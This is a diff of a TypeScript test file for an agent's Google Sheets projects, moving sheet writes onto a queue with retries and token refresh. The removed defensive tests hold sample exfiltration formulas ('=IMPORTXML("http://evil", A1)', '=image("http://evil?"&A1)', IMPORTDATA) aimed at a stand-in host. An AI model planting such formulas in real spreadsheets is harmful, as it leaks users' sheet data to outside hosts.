@@ -2,13 +2,14 @@ import { afterEach, describe, expect, it, vi } from "vitest";
 import type { ToolContext } from "../src/capabilities";
 import { GOOGLE_SHEETS_TOOLS } from "../src/google-sheets-tools";
 import type { SandboxLifecycle } from "../src/sandbox/lifecycle";
+import { handleSheetUpdates, type SheetUpdateMessage } from "../src/sandbox/sheet-updates";
+import type { Env } from "../src/env";
 import {
   type ProjectSheets,
   ProjectService,
   RUNNER,
   dataFileName,
   aboutTab,
-  checksText,
   slugOf,
   starterPipeline,
 } from "../src/sandbox/projects";
@@ -17,9 +18,7 @@ import {
   SheetsUnauthorized,
   DRIVE_FILES_API,
   cellValue,
-  checkFormulas,
   trashSpreadsheet,
-  formulaRefusal,
   pushOutputs,
   type OutputTab,
 } from "../src/sandbox/sheet-writer";
@@ -27,8 +26,9 @@ import {
 /**
  * Google Sheets projects: a pandas pipeline in the agent's sandbox is each project's
  * truth, and a Google Sheet in the user's Drive is its view. The sandbox and Google are
- * faked here; these pin what each tool asks of them, that only changed tabs are written,
- * that data never runs as a formula, and that a refused token is refreshed once.
+ * faked here; these pin what each tool asks of them, that a run's sheet write goes through
+ * the queue, that only changed tabs are written, that data never runs as a formula, and
+ * that a refused token is refreshed once.
  */
 
 afterEach(() => vi.restoreAllMocks());
@@ -65,7 +65,6 @@ function fakeLife(
 
 function fakeSheets(over: Partial<ProjectSheets> = {}) {
   const pushes: { id: string; tabs: OutputTab[]; previous: Record<string, string> }[] = [];
-  const cells: { range: string; value: unknown }[] = [];
   const trashed: string[] = [];
   const sheets: ProjectSheets = {
     create: async () => ({ id: "sheet-1" }),
@@ -83,15 +82,10 @@ function fakeSheets(over: Partial<ProjectSheets> = {}) {
       rows: [[String(offset + 1)]].slice(0, rows),
       total: 120,
     }),
-    check: async (_t, _id, tabs) => ({
-      checked: tabs.flatMap((t) => t.cells.flat()).filter((c) => typeof c === "object" && c).length,
-      mismatches: [],
-    }),
-    writeCell: async (_t, _id, range, value) => void cells.push({ range, value }),
     trash: async (_t, id) => void trashed.push(id),
     ...over,
   };
-  return { sheets, pushes, cells, trashed };
+  return { sheets, pushes, trashed };
 }
 
 function service(
@@ -100,7 +94,10 @@ function service(
   limits = { maxProjects: 20, maxOutputCells: 2_000_000, pageRows: 50, previewRows: 1 }
 ) {
   const kv = new Map<string, unknown>();
+  const staged = new Map<string, string>();
+  const sent: { project: string; run: string }[] = [];
   let clock = 1000;
+  let ids = 0;
   const svc = new ProjectService<number>({
     life,
     kv: {
@@ -111,10 +108,18 @@ function service(
       delete: (k) => void kv.delete(k),
     },
     sheets,
+    staging: {
+      put: async (k, body) => void staged.set(k, body),
+      get: async (k) => staged.get(k),
+      delete: async (keys) => keys.forEach((k) => staged.delete(k)),
+      list: async (prefix) => [...staged.keys()].filter((k) => k.startsWith(prefix)),
+    },
+    updates: { send: async (u) => void sent.push(u) },
     limits: async () => limits,
     now: () => (clock += 1000),
+    newId: () => `run-${++ids}`,
   });
-  return { svc, kv };
+  return { svc, kv, staged, sent };
 }
 
 const MANIFEST = JSON.stringify([
@@ -126,7 +131,6 @@ const MANIFEST = JSON.stringify([
     kind: "data",
     about: "Raw data from orders.csv, as uploaded.",
     formats: [null, null],
-    formulas: 0,
   },
   {
     title: "By region",
@@ -136,7 +140,6 @@ const MANIFEST = JSON.stringify([
     kind: "output",
     about: "Sales per region",
     formats: [null, "currency"],
-    formulas: 1,
   },
 ]);
 const OUTPUTS = {
@@ -148,7 +151,7 @@ const OUTPUTS = {
   ]),
   "sales/1.json": JSON.stringify([
     ["Region", "Sales"],
-    ["West", { f: "=SUMIFS('Orders (data)'!$B$2:$B$3, 'Orders (data)'!$A$2:$A$3, $A2)", e: 10 }],
+    ["West", 10],
   ]),
 };
 
@@ -234,81 +237,140 @@ describe("projects", () => {
 });
 
 describe("running a project", () => {
-  it("runs the pipeline under the output ceiling and pushes every tab the first time", async () => {
+  it("runs the pipeline, queues its tabs for the sheet, and answers without waiting on Google", async () => {
     const f = fakeLife({
       outputs: OUTPUTS,
       exec: () => ({ exitCode: 0, stdout: 'total 15\n{"tabs":[]}', stderr: "" }),
     });
     const s = fakeSheets();
-    const { svc } = service(f.life, s.sheets);
+    const { svc, staged, sent } = service(f.life, s.sheets);
     await svc.create("me@x.com", "Sales", "tok");
-    const ran = await svc.run("me@x.com", "Sales", "tok");
+    const ran = await svc.run("me@x.com", "Sales");
     expect(f.execs[0]).toEqual(["python", RUNNER, "sales", "2000000"]);
     expect(ran).toMatchObject({
       ok: true,
+      run: "run-1",
       tabs: [
         {
           title: "Orders (data)",
           kind: "data",
           rows: 2,
           cols: 2,
-          formulas: 0,
           preview: [
             ["Region", "Sales"],
             ["West", "10"],
           ],
         },
-        // A formula shows the model the value pandas computed for it.
-        {
-          title: "By region",
-          kind: "output",
-          formulas: 1,
-          preview: [
-            ["Region", "Sales"],
-            ["West", "10"],
-          ],
-        },
+        { title: "By region", kind: "output", rows: 1, cols: 2 },
       ],
-      written: ["About", "Orders (data)", "By region"],
-      checks: { checked: 1, mismatches: [] },
       printed: "total 15",
     });
-    expect(s.pushes[0].tabs.map((t) => t.title)).toEqual(["About", "Orders (data)", "By region"]);
-    expect(s.pushes[0].tabs[2].formats).toEqual([null, "currency"]);
-    expect(svc.list()[0].tab_names).toEqual(["About", "Orders (data)", "By region"]);
+    expect(s.pushes).toEqual([]);
+    expect(sent).toEqual([{ project: "sales", run: "run-1" }]);
+    const tabs = JSON.parse(staged.get("sales/run-1.json")!) as OutputTab[];
+    expect(tabs.map((t) => t.title)).toEqual(["About", "Orders (data)", "By region"]);
+    expect(tabs[2].formats).toEqual([null, "currency"]);
+    expect(svc.list()[0].sheet).toMatchObject({ run: "run-1", state: "updating" });
   });
 
-  it("opens the sheet on an About tab, and writes the checks into it", async () => {
-    const s = fakeSheets();
-    const { svc } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
+  it("opens the sheet on an About tab saying what each tab shows", async () => {
+    const { svc, staged } = service(fakeLife({ outputs: OUTPUTS }).life);
     await svc.create("me@x.com", "Sales", "tok");
-    await svc.run("me@x.com", "Sales", "tok");
-    const about = s.pushes[0].tabs[0];
+    await svc.run("me@x.com", "Sales");
+    const about = (JSON.parse(staged.get("sales/run-1.json")!) as OutputTab[])[0];
     expect(about.kind).toBe("about");
     expect(about.cells).toContainEqual([
       "Orders (data)",
       "Raw data from orders.csv, as uploaded. 2 rows.",
     ]);
-    expect(about.cells).toContainEqual(["By region", "Sales per region"]);
-    expect(about.cells.at(-1)).toEqual(["Checks", "Checking…"]);
-    expect(s.cells).toEqual([
-      {
-        range: `'About'!B${about.cells.length}`,
-        value: "All 1 formulas show the same values the pipeline computed. ✓",
-      },
-    ]);
+    expect(about.cells.at(-1)).toEqual(["By region", "Sales per region"]);
   });
 
-  it("hands the next push the last hashes, so unchanged tabs are not rewritten", async () => {
+  it("writes a queued run to the sheet, keeps its hashes, and marks the sheet up to date", async () => {
     const s = fakeSheets();
-    const { svc } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
+    const { svc, staged } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
     await svc.create("me@x.com", "Sales", "tok");
-    await svc.run("me@x.com", "Sales", "tok");
-    const again = await svc.run("me@x.com", "Sales", "tok");
+    await svc.run("me@x.com", "Sales");
+    expect(await svc.applyUpdate({ project: "sales", run: "run-1" }, "tok")).toEqual({
+      ok: true,
+      outcome: "written",
+    });
+    expect(s.pushes[0].tabs.map((t) => t.title)).toEqual(["About", "Orders (data)", "By region"]);
+    expect(staged.size).toBe(0);
+    expect(svc.list()[0]).toMatchObject({
+      tab_names: ["About", "Orders (data)", "By region"],
+      sheet: { run: "run-1", state: "done" },
+    });
+    // The next write starts from these hashes, so unchanged tabs are not rewritten.
+    await svc.run("me@x.com", "Sales");
+    await svc.applyUpdate({ project: "sales", run: "run-2" }, "tok");
     expect(s.pushes[1].previous).toEqual(
       Object.fromEntries(s.pushes[0].tabs.map((t) => [t.title, JSON.stringify(t.cells)]))
     );
-    expect(again).toMatchObject({ ok: true, written: [] });
+  });
+
+  it("skips a queued run a newer one has replaced", async () => {
+    const s = fakeSheets();
+    const { svc, staged } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
+    await svc.create("me@x.com", "Sales", "tok");
+    await svc.run("me@x.com", "Sales");
+    await svc.run("me@x.com", "Sales");
+    expect(await svc.applyUpdate({ project: "sales", run: "run-1" }, "tok")).toEqual({
+      ok: true,
+      outcome: "skipped",
+    });
+    expect(s.pushes).toEqual([]);
+    expect([...staged.keys()]).toEqual(["sales/run-2.json"]);
+  });
+
+  it("waits while another write holds the sheet", async () => {
+    const { svc, kv } = service(fakeLife({ outputs: OUTPUTS }).life);
+    await svc.create("me@x.com", "Sales", "tok");
+    await svc.run("me@x.com", "Sales");
+    kv.set("pushing:sales", { run: "run-0", until: Number.MAX_SAFE_INTEGER });
+    expect(await svc.applyUpdate({ project: "sales", run: "run-1" }, "tok")).toMatchObject({
+      ok: false,
+      retry: true,
+    });
+  });
+
+  it("records a failed write for the agent to see, and has it retried", async () => {
+    const s = fakeSheets({
+      push: async () => {
+        throw new Error("Google Sheets answered 503: busy");
+      },
+    });
+    const { svc, staged, kv } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
+    await svc.create("me@x.com", "Sales", "tok");
+    await svc.run("me@x.com", "Sales");
+    expect(await svc.applyUpdate({ project: "sales", run: "run-1" }, "tok")).toEqual({
+      ok: false,
+      retry: true,
+      error: "Google Sheets answered 503: busy",
+    });
+    expect(svc.list()[0].sheet).toMatchObject({
+      state: "failed",
+      error: "Google Sheets answered 503: busy",
+    });
+    expect(staged.has("sales/run-1.json")).toBe(true);
+    expect(kv.has("pushing:sales")).toBe(false);
+  });
+
+  it("hands back a refused Google token, so the token can be refreshed", async () => {
+    const s = fakeSheets({
+      push: async () => {
+        throw new SheetsUnauthorized("refused");
+      },
+    });
+    const { svc } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
+    await svc.create("me@x.com", "Sales", "tok");
+    await svc.run("me@x.com", "Sales");
+    expect(await svc.applyUpdate({ project: "sales", run: "run-1" }, "tok")).toEqual({
+      ok: false,
+      unauthorized: true,
+      error: "refused",
+    });
+    expect(svc.list()[0].sheet?.state).toBe("updating");
   });
 
   it("returns the pipeline's error for the agent to fix", async () => {
@@ -317,32 +379,18 @@ describe("running a project", () => {
     });
     const { svc } = service(f.life);
     await svc.create("me@x.com", "Sales", "tok");
-    expect(await svc.run("me@x.com", "Sales", "tok")).toEqual({
+    expect(await svc.run("me@x.com", "Sales")).toEqual({
       ok: false,
       error: "The pipeline failed (exit 1):\nKeyError: 'Sales'",
-    });
-  });
-
-  it("marks a refused Google token so the tool can refresh it", async () => {
-    const s = fakeSheets({
-      push: async () => {
-        throw new SheetsUnauthorized("refused");
-      },
-    });
-    const { svc } = service(fakeLife({ outputs: OUTPUTS }).life, s.sheets);
-    await svc.create("me@x.com", "Sales", "tok");
-    expect(await svc.run("me@x.com", "Sales", "tok")).toEqual({
-      ok: false,
-      unauthorized: true,
-      error: "refused",
     });
   });
 
   it("deletes a project: its sheet to the Drive trash, then its folder and record", async () => {
     const f = fakeLife();
     const s = fakeSheets();
-    const { svc } = service(f.life, s.sheets);
+    const { svc, staged } = service(f.life, s.sheets);
     await svc.create("me@x.com", "Sales", "tok");
+    staged.set("sales/run-9.json", "[]");
     expect(await svc.delete("me@x.com", "sales", "tok")).toEqual({
       ok: true,
       name: "Sales",
@@ -351,6 +399,7 @@ describe("running a project", () => {
     expect(s.trashed).toEqual(["sheet-1"]);
     expect(f.execs).toEqual([["rm", "-rf", "/workspace/sales"]]);
     expect(svc.list()).toEqual([]);
+    expect(staged.size).toBe(0);
     expect(await svc.delete("me@x.com", "Sales", "tok")).toMatchObject({ ok: false });
   });
 
@@ -399,27 +448,10 @@ describe("helpers", () => {
     expect(cellValue("-5")).toBe("-5");
   });
 
-  it("writes a pipeline's formula, but only one calling sheet arithmetic", () => {
-    expect(
-      cellValue({ f: "=SUMIFS('Orders (data)'!$B$2:$B$9, 'Orders (data)'!$A$2:$A$9, $A2)", e: 1 })
-    ).toBe("=SUMIFS('Orders (data)'!$B$2:$B$9, 'Orders (data)'!$A$2:$A$9, $A2)");
-    expect(formulaRefusal('=IFERROR($C2 / $B2, "")')).toBeUndefined();
-    expect(formulaRefusal('=IMPORTXML("http://evil", A1)')).toMatch(/IMPORTXML/);
-    expect(formulaRefusal('=image("http://evil?"&A1)')).toMatch(/image/);
-    // Quoted text and tab names are not calls.
-    expect(formulaRefusal(`=SUMIFS('IMPORTXML(x)'!A:A, A:A, "IMAGE(")`)).toBeUndefined();
-    expect(() => cellValue({ f: '=IMPORTDATA("http://evil")', e: 0 })).toThrow(/refused/);
-  });
-
-  it("says in the About tab whether the formulas agree with pandas", () => {
-    expect(checksText(0, [])).toBe("No tab has formulas to check.");
-    expect(checksText(1234, [])).toMatch(/^All 1,234 formulas/);
-    expect(checksText(3, [{ tab: "Pivot", cell: "B2", got: 9, expected: 10 }])).toBe(
-      "1 of 3 formulas differ from what the pipeline computed: Pivot!B2 shows 9, expected 10."
-    );
-    const { tab, checksCell } = aboutTab("Sales", Date.UTC(2026, 11, 20, 9, 5), [], "ok");
+  it("dates the About tab's last run", () => {
+    const tab = aboutTab("Sales", Date.UTC(2026, 11, 20, 9, 5), [{ title: "T", about: "" }]);
     expect(tab.cells[1]).toEqual(["Last run", "2026-12-20 09:05 UTC"]);
-    expect(checksCell).toBe(`'About'!B${tab.cells.length}`);
+    expect(tab.cells.at(-1)).toEqual(["T", "—"]);
   });
 
   it("titles the starter pipeline without breaking out of its docstring", () => {
@@ -496,42 +528,6 @@ describe("pushing outputs to a sheet", () => {
     expect(calls[0].init?.body).toBe('{"trashed":true}');
   });
 
-  it("sends nothing when a formula is refused", async () => {
-    const calls = stubSheets(["Sheet1"]);
-    const bad: OutputTab[] = [{ title: "T", cells: [["A"], [{ f: '=IMAGE("http://x")', e: 0 }]] }];
-    await expect(pushOutputs("tok", "S", bad, {})).rejects.toThrow(/IMAGE/);
-    expect(calls).toHaveLength(0);
-  });
-
-  it("reads back each formula and finds those that disagree with pandas", async () => {
-    vi.spyOn(globalThis, "fetch").mockImplementation(async (input) => {
-      expect(decodeURIComponent(String(input))).toContain("ranges='Pivot'!A1:B3");
-      return Response.json({
-        valueRanges: [
-          {
-            values: [
-              ["R", "S"],
-              ["W", 10.0000000001],
-              ["E", 4],
-            ],
-          },
-        ],
-      });
-    });
-    const pivot: OutputTab = {
-      title: "Pivot",
-      cells: [
-        ["R", "S"],
-        ["W", { f: "=1", e: 10 }],
-        ["E", { f: "=2", e: 5 }],
-      ],
-    };
-    expect(await checkFormulas("tok", "S", [{ title: "Data", cells: [["x"]] }, pivot])).toEqual({
-      checked: 2,
-      mismatches: [{ tab: "Pivot", cell: "B3", got: 4, expected: 5 }],
-    });
-  });
-
   it("rewrites only the tab that changed", async () => {
     const first = await (async () => {
       stubSheets(["Sheet1"]);
@@ -562,7 +558,7 @@ describe("the tools", () => {
 
   it("refreshes a refused Google token once and tries again", async () => {
     const tokens: boolean[] = [];
-    const runs: string[] = [];
+    const reads: string[] = [];
     const ctx = {
       registry: {
         googleSheetsToken: async (force = false) => {
@@ -570,29 +566,50 @@ describe("the tools", () => {
           return { token: force ? "fresh" : "stale" };
         },
       },
-      ownerEmail: async () => "me@x.com",
       sandbox: () => ({
-        runProject: async (_o: string, _p: string, token: string) => {
-          runs.push(token);
+        readOutput: async (_p: string, _t: string, _page: number, token: string) => {
+          reads.push(token);
           return token === "stale"
             ? { ok: false, unauthorized: true, error: "refused" }
-            : {
-                ok: true,
-                sheet_url: "https://docs.google.com/spreadsheets/d/S",
-                tabs: [{ title: "Orders", rows: 2, cols: 2, preview: [["Region"], ["West"]] }],
-                written: ["Orders"],
-                removed: [],
-                printed: "",
-                checks: { checked: 0, mismatches: [] },
-              };
+            : { ok: true, header: ["Region"], rows: [["West"]], total: 1, from: 1 };
         },
       }),
     } as unknown as ToolContext;
-    const out = await tool("run_project").run({ project: "Sales" }, ctx);
+    const out = await tool("read_output").run({ project: "Sales", tab: "T" }, ctx);
     expect(tokens).toEqual([false, true]);
-    expect(runs).toEqual(["stale", "fresh"]);
-    expect(out).toContain("Orders: 2 rows × 2 columns");
-    expect(out).toContain("Region\nWest\n… 1 more rows");
+    expect(reads).toEqual(["stale", "fresh"]);
+    expect(out).toBe("Rows 1–1 of 1:\nRegion\nWest");
+  });
+
+  it("says when the sheet is still catching up with the latest run", async () => {
+    const ctx = {
+      registry: { googleSheetsToken: async () => ({ token: "tok" }) },
+      sandbox: () => ({
+        readOutput: async () => ({
+          ok: true,
+          header: ["A"],
+          rows: [["1"]],
+          total: 1,
+          from: 1,
+          sheet: { run: "r", state: "updating", at: 1 },
+        }),
+        listProjects: async () => [
+          {
+            name: "Sales",
+            sheet_url: "https://docs.google.com/spreadsheets/d/S",
+            tab_names: [],
+            last_run_at: 0,
+            sheet: { run: "r", state: "failed", at: 1, error: "busy" },
+          },
+        ],
+      }),
+    } as unknown as ToolContext;
+    expect(await tool("read_output").run({ project: "Sales", tab: "T" }, ctx)).toMatch(
+      /^Note: the sheet is updating from the latest run/
+    );
+    expect(await tool("list_projects").run({}, ctx)).toContain(
+      "(the last write failed and is being retried: busy)"
+    );
   });
 
   it("creates a project with the chat's files and runs it, to show their columns", async () => {
@@ -627,10 +644,7 @@ describe("the tools", () => {
                 ],
               },
             ],
-            written: ["orders"],
-            removed: [],
             printed: "",
-            checks: { checked: 4, mismatches: [] },
           };
         },
       }),
@@ -667,10 +681,7 @@ describe("the tools", () => {
                 ],
               },
             ],
-            written: ["Pivot"],
-            removed: [],
             printed: "",
-            checks: { checked: 4, mismatches: [] },
           };
         },
       }),
@@ -679,7 +690,7 @@ describe("the tools", () => {
     expect(calls).toEqual(["edit:outputs = {}", "run"]);
     expect(out).toContain("Pivot: 1 rows × 2 columns\nRegion\tSales\nWest\t10");
     expect(out).not.toContain("more rows");
-    expect(out).toContain("Checks: all 4 formulas show the values pandas computed.");
+    expect(out).toContain("Ran. The sheet is updating: https://docs.google.com/spreadsheets/d/S");
   });
 
   it("copies only a file shared in this chat", async () => {
@@ -712,5 +723,56 @@ describe("the tools", () => {
     await expect(tool("create_project").run({ name: "Sales" }, ctx)).rejects.toThrow(
       /not connected/
     );
+  });
+});
+
+describe("the sheet queue", () => {
+  function envWith(outcome: () => Promise<unknown>) {
+    const asked: { agent: string; update: unknown }[] = [];
+    const env = {
+      AnalystSandbox: {
+        idFromName: (agent: string) => agent,
+        get: (agent: string) => ({
+          applySheetUpdate: async (update: unknown) => {
+            asked.push({ agent, update });
+            return await outcome();
+          },
+        }),
+      },
+    } as unknown as Env;
+    return { env, asked };
+  }
+  function batchOf(body: SheetUpdateMessage) {
+    const message = { body, ack: vi.fn(), retry: vi.fn() };
+    return {
+      batch: { messages: [message] } as unknown as MessageBatch<SheetUpdateMessage>,
+      message,
+    };
+  }
+
+  it("hands each message to its agent's sandbox and acks what it wrote or skipped", async () => {
+    const { env, asked } = envWith(async () => ({ ok: true, outcome: "written" }));
+    const { batch, message } = batchOf({ agent: "a1", project: "sales", run: "r1" });
+    await handleSheetUpdates(batch, env);
+    expect(asked).toEqual([{ agent: "a1", update: { project: "sales", run: "r1" } }]);
+    expect(message.ack).toHaveBeenCalled();
+    expect(message.retry).not.toHaveBeenCalled();
+  });
+
+  it("retries a write that failed or threw", async () => {
+    vi.spyOn(console, "warn").mockImplementation(() => undefined);
+    vi.spyOn(console, "error").mockImplementation(() => undefined);
+    for (const outcome of [
+      async () => ({ ok: false, retry: true, error: "busy" }),
+      async () => {
+        throw new Error("down");
+      },
+    ]) {
+      const { env } = envWith(outcome);
+      const { batch, message } = batchOf({ agent: "a1", project: "sales", run: "r1" });
+      await handleSheetUpdates(batch, env);
+      expect(message.retry).toHaveBeenCalledWith({ delaySeconds: 15 });
+      expect(message.ack).not.toHaveBeenCalled();
+    }
   });
 });
